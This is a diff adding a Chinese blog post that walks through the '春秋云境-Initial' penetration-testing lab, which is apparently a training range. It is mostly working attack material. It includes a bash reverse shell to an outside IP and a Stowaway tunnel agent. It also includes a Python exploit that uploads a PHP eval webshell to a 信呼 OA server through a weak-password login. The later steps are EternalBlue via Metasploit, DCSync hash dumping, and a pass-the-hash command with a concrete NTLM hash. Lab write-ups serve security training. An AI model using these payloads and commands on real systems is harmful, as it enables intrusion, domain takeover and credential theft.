@@ -1,0 +1,71 @@
+{
+  "title": "春秋云境-Initial",
+  "date": "2025-08-30T21:01:30+08:00",
+  "lastmod": "2025-09-21T21:32:08+08:00",
+  "draft": false,
+  "url": "/2025/08/30/春秋云境-initial/",
+  "wordpress_id": 648,
+  "wordpress_source": "https://sun1028.top/2025/08/30/%e6%98%a5%e7%a7%8b%e4%ba%91%e5%a2%83-initial/",
+  "description": "fscan扫一下 直接出漏洞类型 掏出武器库，直接锁定tp工具打马 一键打入，蚁剑直连 找一圈没找到，用虚拟终 […]",
+  "categories": [
+    "云境"
+  ],
+  "tags": []
+}
+
+<p class="wp-block-paragraph">fscan扫一下</p>
+<p class="wp-block-paragraph">直接出漏洞类型</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250609205215814-1024x466.png"><img alt="" class="wp-image-649" data-original="/wp-content/uploads/2025/08/image-20250609205215814-1024x466.png" decoding="async" height="466" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/08/image-20250609205215814-1024x466.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">掏出武器库，直接锁定tp工具打马</p>
+<p class="wp-block-paragraph">一键打入，蚁剑直连</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250609205542556-1024x378.png"><img alt="" class="wp-image-650" data-original="/wp-content/uploads/2025/08/image-20250609205542556-1024x378.png" decoding="async" height="378" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/08/image-20250609205542556-1024x378.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">找一圈没找到，用虚拟终端看，root权限没有，看sudo位，出现的是mysql，而且免密</p>
+<pre class="wp-block-preformatted">sudo -l</pre>
+<p class="wp-block-paragraph">那就是mysql的sudo提权</p>
+<p class="wp-block-paragraph">查看文件</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250609210152523.png"><img alt="" class="wp-image-651" data-original="/wp-content/uploads/2025/08/image-20250609210152523.png" decoding="async" height="234" loading="lazy" sizes="auto, (max-width: 520px) 100vw, 520px" src="/wp-content/uploads/2025/08/image-20250609210152523.png" width="520"/></div></figure>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250609210033923.png"><img alt="" class="wp-image-652" data-original="/wp-content/uploads/2025/08/image-20250609210033923.png" decoding="async" height="676" loading="lazy" sizes="auto, (max-width: 1012px) 100vw, 1012px" src="/wp-content/uploads/2025/08/image-20250609210033923.png" width="1012"/></div></figure>
+<p class="wp-block-paragraph">接下来扫内网，利用蚁剑上传一个fscan去扫，上传到<code>tmp</code>下，记得修改权限</p>
+<pre class="wp-block-preformatted">cd tmp<br/>chmod +x *</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250609210239990.png"><img alt="" class="wp-image-653" data-original="/wp-content/uploads/2025/08/image-20250609210239990.png" decoding="async" height="275" loading="lazy" sizes="auto, (max-width: 584px) 100vw, 584px" src="/wp-content/uploads/2025/08/image-20250609210239990.png" width="584"/></div></figure>
+<p class="wp-block-paragraph">但是不知道为什么我在蚁剑上运行fscan就没有，所以觉得去反弹shell</p>
+<pre class="wp-block-preformatted">bash -c 'exec bash -i &amp;&gt;/dev/tcp/39.107.xxx.xxx/2333 &lt;&amp;1'</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250609210940825.png"><img alt="" class="wp-image-654" data-original="/wp-content/uploads/2025/08/image-20250609210940825.png" decoding="async" height="356" loading="lazy" sizes="auto, (max-width: 657px) 100vw, 657px" src="/wp-content/uploads/2025/08/image-20250609210940825.png" width="657"/></div></figure>
+<p class="wp-block-paragraph">扫一下内网</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250610215612864-1024x400.png"><img alt="" class="wp-image-655" data-original="/wp-content/uploads/2025/08/image-20250610215612864-1024x400.png" decoding="async" height="400" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/08/image-20250610215612864-1024x400.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">可以看到内网有<code>172.22.1.18</code>信呼协同，还有MS17-010漏洞</p>
+<p class="wp-block-paragraph">做一个内网通信，可以用frp也可以用stowaway(<a href="https://github.com/ph4ntonn/Stowaway/releases/tag/v2.2">https://github.com/ph4ntonn/Stowaway/releases/tag/v2.2</a>)</p>
+<p class="wp-block-paragraph">先在服务器运行admin文件后，再在靶机上运行agent得到响应</p>
+<p class="wp-block-paragraph">找到对应linux靶机的agent传到靶机上，admin传到自己服务器上</p>
+<pre class="wp-block-preformatted">./linux_x64_admin -l 1234 -s 123<br/>​<br/>./linux_x64_agent -c 39.107.115.191:1234 -s 123 --reconnect 8</pre>
+<p class="wp-block-paragraph">服务器上</p>
+<pre class="wp-block-preformatted">use 0<br/>socks 5555</pre>
+<p class="wp-block-paragraph">通过sockes可以实现内网通信了，使用proxifier弄一个全局代理</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250611192647183.png"><img alt="" class="wp-image-656" data-original="/wp-content/uploads/2025/08/image-20250611192647183.png" decoding="async" height="33" loading="lazy" sizes="auto, (max-width: 508px) 100vw, 508px" src="/wp-content/uploads/2025/08/image-20250611192647183.png" width="508"/></div></figure>
+<p class="wp-block-paragraph">记得配置浏览器的代理</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250611193243512.png"><img alt="" class="wp-image-657" data-original="/wp-content/uploads/2025/08/image-20250611193243512.png" decoding="async" height="366" loading="lazy" sizes="auto, (max-width: 982px) 100vw, 982px" src="/wp-content/uploads/2025/08/image-20250611193243512.png" width="982"/></div></figure>
+<p class="wp-block-paragraph">去访问可得，以此将内网资源带到本地浏览器</p>
+<p class="wp-block-paragraph">弱口令登陆</p>
+<pre class="wp-block-preformatted">admin/amdin123</pre>
+<p class="wp-block-paragraph">登陆后直接利用poc，打一个文件上传nday</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250610170824829-1024x536.png"><img alt="" class="wp-image-658" data-original="/wp-content/uploads/2025/08/image-20250610170824829-1024x536.png" decoding="async" height="536" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/08/image-20250610170824829-1024x536.png" width="1024"/></div></figure>
+<pre class="wp-block-preformatted">import requests<br/>​<br/>session = requests.session()<br/>​<br/>url_pre = 'http://172.22.1.18/'<br/>url1 = url_pre + '?a=check&amp;m=login&amp;d=&amp;ajaxbool=true&amp;rnd=533953'<br/>url2 = url_pre + '/index.php?a=upfile&amp;m=upload&amp;d=public&amp;maxsize=100&amp;ajaxbool=true&amp;rnd=798913'<br/>url3 = url_pre + '/task.php?m=qcloudCos|runt&amp;a=run&amp;fileid=11'<br/>​<br/>data1 = {<br/>    'rempass': '0',<br/>    'jmpass': 'false',<br/>    'device': '1625884034525',<br/>    'ltype': '0',<br/>    'adminuser': 'YWRtaW4=',<br/>    'adminpass': 'YWRtaW4xMjM=',<br/>    'yanzm': ''<br/>}<br/>​<br/>​<br/>r = session.post(url1, data=data1)<br/>r = session.post(url2, files={'file': open('1.php', 'r+')})<br/>​<br/>filepath = str(r.json()['filepath'])<br/>filepath = "/" + filepath.split('.uptemp')[0] + '.php'<br/>id = r.json()['id']<br/>print(id)<br/>print(filepath)<br/>url3 = url_pre + f'/task.php?m=qcloudCos|runt&amp;a=run&amp;fileid={id}'<br/>​<br/>r = session.get(url3)<br/>r = session.get(url_pre + filepath + "?a=system('dir');")<br/>print(r.text)</pre>
+<pre class="wp-block-preformatted">&lt;?php eval($_POST[1]);?&gt;</pre>
+<p class="wp-block-paragraph">POC打进去</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250610172118927-1024x428.png"><img alt="" class="wp-image-659" data-original="/wp-content/uploads/2025/08/image-20250610172118927-1024x428.png" decoding="async" height="428" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/08/image-20250610172118927-1024x428.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">路径查看木马成功写入</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250610172857757.png"><img alt="" class="wp-image-660" data-original="/wp-content/uploads/2025/08/image-20250610172857757.png" decoding="async" height="609" loading="lazy" sizes="auto, (max-width: 759px) 100vw, 759px" src="/wp-content/uploads/2025/08/image-20250610172857757.png" width="759"/></div></figure>
+<p class="wp-block-paragraph">找到flag2</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250610172800637.png"><img alt="" class="wp-image-661" data-original="/wp-content/uploads/2025/08/image-20250610172800637.png" decoding="async" height="530" loading="lazy" sizes="auto, (max-width: 989px) 100vw, 989px" src="/wp-content/uploads/2025/08/image-20250610172800637.png" width="989"/></div></figure>
+<p class="wp-block-paragraph">还剩一台靶机ms17-010</p>
+<p class="wp-block-paragraph">先永恒之蓝直接打</p>
+<pre class="wp-block-preformatted">proxychains4 msfconsole    //做好代理连接，利用msf模块直接打<br/>use exploit/windows/smb/ms17_010_eternalblue<br/>set payload windows/x64/meterpreter/bind_tcp_uuid<br/>set RHOSTS 172.22.1.21<br/>exploit</pre>
+<p class="wp-block-paragraph">得到system权限后用creds_all等命令收集内网凭据，而我们控制的这台机器是有DCSync的权限的(因为这个是DC1，也就是域控制器), 所以能直接从域控上导出Hash</p>
+<pre class="wp-block-preformatted">load kiwi<br/>kiwi_cmd "lsadump::dcsync /domain:xiaorang.lab /all /csv" exit</pre>
+<p class="wp-block-paragraph">用crackmapexec打hash传递</p>
+<pre class="wp-block-preformatted">proxychains4 crackmapexec smb 172.22.1.2 -u administrator -H10cf89a850fb1cdbe6bb432b859164c8 -d xiaorang.lab -x "type Users\Administrator\flag\flag03.txt"</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250610175258449-1024x542.png"><img alt="" class="wp-image-662" data-original="/wp-content/uploads/2025/08/image-20250610175258449-1024x542.png" decoding="async" height="542" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/08/image-20250610175258449-1024x542.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">考点是hash传递</p>
+<p class="wp-block-paragraph">msf打永恒得到system权限，利用load wiki得到用户hash</p>
+<p class="wp-block-paragraph">利用全局代理模式进行攻击打入，直接借助用户hash打入admin权限，得到被攻击机权限</p>
+
